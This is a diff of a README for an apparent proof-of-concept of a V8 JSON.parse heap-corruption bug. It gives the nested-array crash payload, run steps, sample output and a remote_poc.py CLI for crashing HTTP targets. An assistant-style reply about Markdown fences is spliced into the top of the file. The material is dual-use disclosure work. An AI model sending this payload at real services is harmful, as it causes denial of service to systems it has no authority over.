@@ -1,3 +1,20 @@
+I see the exact issue in your screenshot:
+
+Look inside the grey box:
+- It has the words `bash` and `text` as plain text.
+- That happened because the triple backticks (```` ```bash ```` / ```` ```text ````) got stripped or missed when pasting. Without the closing ```` ``` ````, the very first code block (`curl -O ...`) never closed—so **GitHub swallowed the entire rest of your README into one giant code box**.
+
+### Fix (copy-safe version below)
+
+This version uses `~~~` instead of triple backticks and has **no `bash`/`text` labels**, so it cannot swallow the rest of the file.
+
+**Steps:**
+1. On GitHub, click the pencil icon to edit `README.md`.
+2. Press `Ctrl+A` then `Delete` to wipe everything.
+3. Copy **everything** from the code box below (starting at `# ParseFall`) and paste it in.
+4. Click the **Preview** tab before committing—you should see proper headings, separate small grey command boxes, and a table.
+
+```text
 # ParseFall
 
 A proof-of-concept for **CVE-2026-143945** — the Node.js V8 JSON parser bug
@@ -28,12 +45,16 @@ grab them from `nodejs.org/dist/` if you want to reproduce locally.
 
 **Step 1** — grab a vulnerable Node build:
 
-    curl -O https://nodejs.org/dist/v26.15.0/node-v26.15.0-linux-x64.tar.xz
-    tar xf node-v26.15.0-linux-x64.tar.xz
+~~~
+curl -O https://nodejs.org/dist/v26.15.0/node-v26.15.0-linux-x64.tar.xz
+tar xf node-v26.15.0-linux-x64.tar.xz
+~~~
 
 **Step 2** — run the local PoC:
 
-    ./node-v26.15.0-linux-x64/bin/node poc/local_poc.js
+~~~
+./node-v26.15.0-linux-x64/bin/node poc/local_poc.js
+~~~
 
 If the build is vulnerable, `split()` returns a `string` where it should
 return an `Array`. That's the bug — `JSON.parse` corrupted the heap during
@@ -41,13 +62,15 @@ its own error path.
 
 **Step 3** — if you want the remote demo, open a second terminal:
 
-    # Terminal A
-    ./node-v26.15.0-linux-x64/bin/node poc/http-target.js
-    # -> listening on 127.0.0.1:18080
+~~~
+# Terminal A
+./node-v26.15.0-linux-x64/bin/node poc/http-target.js
+# -> listening on 127.0.0.1:18080
 
-    # Terminal B
-    python3 poc/remote_poc.py 127.0.0.1 18080
-    # -> [target] connection FAILED: ... consistent with a crash (DoS)
+# Terminal B
+python3 poc/remote_poc.py 127.0.0.1 18080
+# -> [target] connection FAILED: ... consistent with a crash (DoS)
+~~~
 
 Terminal A dies. That's the DoS.
 
@@ -57,11 +80,13 @@ Terminal A dies. That's the DoS.
 
 It's `'[1,\n'` repeated ten thousand times, then `'1]'`:
 
-    [1,
-    [1,
-    [1,
-      ... x 10000 ...
-    1]
+~~~
+[1,
+[1,
+[1,
+  ... x 10000 ...
+1]
+~~~
 
 Three properties matter:
 
@@ -82,19 +107,23 @@ bug. Above it, the crash becomes reliable.
 
 On a **vulnerable** build (`26.15.0`):
 
-    [*] Node v26.15.0 | V8 14.6
-    [*] Payload depth: 10000 (threshold: ~7200)
-    [1] JSON.parse threw: SyntaxError — caught (this is NOT the bug)
-    [2] split('\n') on reused string:
-        typeof   = string
-        isArray  = false
-        length   = 3
+~~~
+[*] Node v26.15.0 | V8 14.6
+[*] Payload depth: 10000 (threshold: ~7200)
+[1] JSON.parse threw: SyntaxError — caught (this is NOT the bug)
+[2] split('\n') on reused string:
+    typeof   = string
+    isArray  = false
+    length   = 3
 
-    [!] VULNERABLE: String.prototype.split() returned a non-Array value.
+[!] VULNERABLE: String.prototype.split() returned a non-Array value.
+~~~
 
 On a **fixed** build (`26.15.1`):
 
-    [+] split() returned a proper Array — build appears FIXED.
+~~~
+[+] split() returned a proper Array — build appears FIXED.
+~~~
 
 The `length = 3` is the giveaway. The corrupted value reads the first three
 characters of the payload (`[1,`) and calls that the string's length. On
@@ -122,23 +151,29 @@ corrupting request.
 
 ## CLI reference
 
-### `remote_poc.py`
+**`remote_poc.py`**
 
-    python3 remote_poc.py <host> <port> [options]
+~~~
+python3 remote_poc.py <host> <port> [options]
 
-      --path PATH       HTTP path to POST to          (default: /)
-      --depth N         JSON nesting depth             (default: 10000)
-      --tls             Use TLS (HTTPS targets)
-      --timeout N       Socket timeout in seconds      (default: 10)
-      --dry-run         Print payload shape, send nothing
+  --path PATH       HTTP path to POST to          (default: /)
+  --depth N         JSON nesting depth             (default: 10000)
+  --tls             Use TLS (HTTPS targets)
+  --timeout N       Socket timeout in seconds      (default: 10)
+  --dry-run         Print payload shape, send nothing
+~~~
 
-### `local_poc.js`
+**`local_poc.js`**
 
-    node local_poc.js [depth]      # default: 10000
+~~~
+node local_poc.js [depth]      # default: 10000
+~~~
 
-### `http-target.js`
+**`http-target.js`**
 
-    node http-target.js [port]     # default: 18080
+~~~
+node http-target.js [port]     # default: 18080
+~~~
 
 ---
 
@@ -223,3 +258,4 @@ Computer Misuse Act, Pakistan PECA 2016, and equivalents elsewhere.
 The authors take no responsibility for misuse. If you're testing a service
 you're responsible for, use `--dry-run` first to confirm the payload shape,
 then run against a staging instance, not production.
+```
